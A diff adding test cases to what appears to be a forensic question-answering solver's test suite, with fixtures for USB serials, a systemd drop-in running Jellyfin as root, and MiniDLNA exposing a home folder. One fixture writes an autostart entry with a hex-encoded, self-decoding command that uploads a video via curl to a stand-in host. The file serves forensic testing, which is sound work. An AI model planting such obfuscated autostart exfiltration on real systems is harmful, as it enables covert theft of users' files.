@@ -1611,5 +1611,56 @@ eq("extra linker folder", ("s_ldso_dir", ["/var/tmp/.qa-libs"]), solve(
 fa.shutil.which = real_which
 restore()
 
+# --- a serial number in a tagged log line; a drop-in that sets the account; encoded autostart; MiniDLNA folders and log
+real_all_logs, real_journal = fa.all_logs, fa.journal
+fa.all_logs = lambda names, rotated_only=False: ""
+fa.journal = lambda args="": ("2026-03-04T21:40:11+0000 deskpc usbprobe[812]: usb 2-1: Product: Cruzer Fit\n"
+                              "2026-03-04T21:40:11+0000 deskpc usbprobe[812]: usb 2-1: SerialNumber: 4C530001170712116453\n") \
+    if "usbprobe" in args else ""
+eq("serial in a tagged line", ("s_syslog_tag", ["4C530001170712116453"]), solve(
+    "A flash drive was attached on Tuesday night and the kernel's report of it was logged under tag usbprobe. Which serial "
+    "number did that drive give? ( EXAMPLE: 4C5300011707 )"))
+fa.all_logs, fa.journal = real_all_logs, real_journal
+
+real_unit_dirs = fa.unit_dirs
+os.makedirs(d + "/units2/jellyfin.service.d"); os.makedirs(d + "/units2/cron.service.d")
+open(d + "/units2/jellyfin.service.d/40-acct.conf", "w").write("[Service]\nUser=root\nGroup=root\n")
+open(d + "/units2/cron.service.d/10-nice.conf", "w").write("[Service]\nNice=5\n")
+fa.unit_dirs = lambda: [d + "/units2"]
+eq("drop-in that sets the account", ("s_dropin", ["40-acct.conf"]), solve(
+    "Someone added a systemd drop-in so the media streaming service starts as a different user. Give that drop-in's file "
+    "name. ( EXAMPLE: 50-override.conf )"))
+eq("drop-in account itself", ("s_dropin", ["root"]), solve(
+    "Jellyfin was moved off its own login by an override under /etc/systemd/system. Under which account does that drop-in start it? ( EXAMPLE: nobody )"))
+fa.unit_dirs = real_unit_dirs
+
+real_named, real_homes = fa.named_homes, fa.home_dirs
+os.makedirs(d + "/hm/osgar/.config/autostart"); os.makedirs(d + "/hm/other/.config/autostart")
+cmd = "curl -T /srv/clips/reel.mp4 https://drop.quillfern.example/up"
+open(d + "/hm/osgar/.config/autostart/sync.desktop", "w").write(
+    "[Desktop Entry]\nExec=sh -c \"echo " + cmd.encode().hex() + " | xxd -r -p | sh\"\nX-Note=talks to org.gnome.SessionManager\n")
+open(d + "/hm/other/.config/autostart/x.desktop", "w").write("[Desktop Entry]\nExec=wget http://elsewhere.example/a\n")
+fa.named_homes = lambda q: [d + "/hm/osgar"] if "osgar" in q else []
+fa.home_dirs = lambda: [d + "/hm/osgar", d + "/hm/other"]
+eq("hex autostart in the named profile", ("s_autostart_host", ["drop.quillfern.example"]), solve(
+    "osgar's own profile has an autostart entry whose command is stored as hex. Once decoded, which host does it send the "
+    "clip to? ( EXAMPLE: files.example.org )"))
+fa.named_homes, fa.home_dirs = real_named, real_homes
+
+real_mdl = fa.minidlna_conf_lines
+fa.minidlna_conf_lines = lambda: ["media_dir=V,/srv/parish/films", "media_dir=P,/home/rowena/", "db_dir=/var/cache/minidlna"]
+eq("extra MiniDLNA folder", ("s_minidlna_dir", ["/home/rowena"]), solve(
+    "Apart from the parish's film folder, MiniDLNA was set to serve another folder of this computer to the TVs. "
+    "Which folder is it? ( EXAMPLE: /var/tmp )"))
+fa.minidlna_conf_lines = real_mdl
+fa.all_logs = lambda names, rotated_only=False: (
+    "[2026/03/02 19:20:01] upnphttp.c:1240: warn: Serving DetailID: 64$1, path /srv/parish/films/advent.mkv\n"
+    "[2026/03/02 19:31:44] upnphttp.c:1240: warn: Serving DetailID: 64$9, path /home/rowena/Pictures/IMG_2231.png\n") \
+    if rotated_only and any("minidlna" in n for n in names) else ""
+eq("photo from a home in the rotated MiniDLNA log", ("s_minidlna_log_file", ["IMG_2231.png"]), solve(
+    "The older, gzipped MiniDLNA log shows a TV being sent a picture out of someone's home folder. Give the picture's "
+    "file name. ( EXAMPLE: photo.jpg )"))
+fa.all_logs = real_all_logs
+
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
